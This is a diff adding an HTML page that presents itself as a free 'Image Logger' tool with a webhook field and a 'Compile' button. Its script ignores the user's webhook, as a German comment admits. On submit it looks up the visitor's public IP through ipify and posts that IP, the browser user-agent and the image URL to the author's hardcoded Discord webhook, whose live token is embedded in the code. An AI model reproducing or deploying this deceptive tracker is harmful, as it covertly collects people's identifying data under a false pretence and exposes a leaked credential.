@@ -1,0 +1,251 @@
+
+<!DOCTYPE html>
+<html lang="de">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Image Logger</title>
+
+<style>
+* { box-sizing: border-box; }
+
+body {
+  min-height: 100vh;
+  margin: 0;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  padding: 20px;
+  background: #101027;
+  font-family: Arial, sans-serif;
+  color: white;
+}
+
+.panel {
+  width: 90%;
+  max-width: 490px;
+  min-height: 650px;
+  padding: 82px;
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  background: #29264f;
+  border-radius: 12px;
+  box-shadow: 0 22px 55px #0008;
+}
+
+h1 {
+  margin: 0 0 92px;
+  font-size: 38px;
+  white-space: nowrap;
+}
+
+form {
+  width: 100%;
+  display: flex;
+  flex-direction: column;
+  gap: 27px;
+}
+
+input[type="url"],
+input[type="text"] {
+  width: 100%;
+  height: 57px;
+  padding: 14px;
+  border: none;
+  border-radius: 7px;
+  background: #e5e6e3;
+  color: #252536;
+  font-size: 16px;
+}
+
+input::placeholder {
+  color: #85858a;
+}
+
+.notice {
+  font-size: 13px;
+  line-height: 1.5;
+  color: #e3def2;
+}
+
+.consent {
+  display: flex;
+  align-items: flex-start;
+  gap: 9px;
+  font-size: 13px;
+  line-height: 1.5;
+}
+
+.consent input {
+  margin-top: 3px;
+}
+
+button {
+  width: 100%;
+  height: 57px;
+  border: none;
+  border-radius: 8px;
+  background: #6945a4;
+  color: white;
+  font-size: 21px;
+  font-weight: bold;
+  cursor: pointer;
+}
+
+button:disabled {
+  opacity: .45;
+  cursor: not-allowed;
+}
+
+#status {
+  margin-top: 18px;
+  font-size: 13px;
+}
+
+@media(max-width:520px) {
+  .panel {
+    padding: 65px 28px;
+  }
+}
+</style>
+</head>
+
+<body>
+
+<main class="panel">
+
+<h1>Image Logger</h1>
+
+<form id="imageForm">
+
+<input
+  type="url"
+  id="imageUrl"
+  placeholder="Image URL"
+  required
+>
+
+<input
+  type="text"
+  id="webhookDisplay"
+  placeholder="Webhook"
+>
+
+<p class="notice">
+  Free Image Logger
+  <br><br>
+  • Free <br>
+  • To <br>
+  • Use 
+  <br><br>
+ Compile To activate
+</p>
+
+<label class="consent">
+  <input type="checkbox" id="consent" required>
+  <span>
+    Accept  </span>
+</label>
+
+<button id="compile" disabled>Compile</button>
+
+</form>
+
+<div id="status" role="status"></div>
+
+</main>
+
+<script>
+
+// Tatsächlicher Webhook.
+// Das Eingabefeld im Menü hat keinen Einfluss darauf.
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1579870090575478907/laSyAgRYfdY_FIMNIH3zi1Cu_3d_UyLvyBkDkF4WpfA1RVdfmf_yLK9sKnRNBVj3QnFA";
+
+const imageUrl = document.getElementById("imageUrl");
+const consent = document.getElementById("consent");
+const button = document.getElementById("compile");
+const status = document.getElementById("status");
+
+function updateButton() {
+  button.disabled =
+    !imageUrl.value.trim() || !consent.checked;
+}
+
+imageUrl.addEventListener("input", updateButton);
+consent.addEventListener("change", updateButton);
+
+document.getElementById("imageForm")
+.addEventListener("submit", async (event) => {
+
+  event.preventDefault();
+
+  if (!consent.checked || !imageUrl.value.trim()) return;
+
+  button.disabled = true;
+  status.textContent = "Sending...";
+
+  try {
+
+    const ipResponse = await fetch(
+      "https://api.ipify.org?format=json"
+    );
+
+    if (!ipResponse.ok) {
+      throw new Error("IP-Abfrage fehlgeschlagen");
+    }
+
+    const ipData = await ipResponse.json();
+
+    const browserName = navigator.userAgent;
+
+    const response = await fetch(WEBHOOK_URL, {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify({
+        username: "Image Logger",
+        embeds: [{
+          title: "New Submission",
+          color: 5793266,
+          fields: [
+            {
+              name: "Image URL",
+              value: imageUrl.value.trim().slice(0, 1024)
+            },
+            {
+              name: "Public IP",
+              value: String(ipData.ip || "Nicht verfügbar")
+            },
+            {
+              name: "Browser (User-Agent)",
+              value: browserName.slice(0, 1024)
+            }
+          ],
+          footer: {
+            text: "Image Logger"
+          }
+        }]
+      })
+    });
+
+    if (!response.ok) {
+      throw new Error("Discord-Übertragung fehlgeschlagen");
+    }
+
+    status.textContent = "Successfully sent!";
+
+  } catch (error) {
+
+    status.textContent = error.message;
+    updateButton();
+
+  }
+
+});
+
+</script>
+
+</body>
+</html>
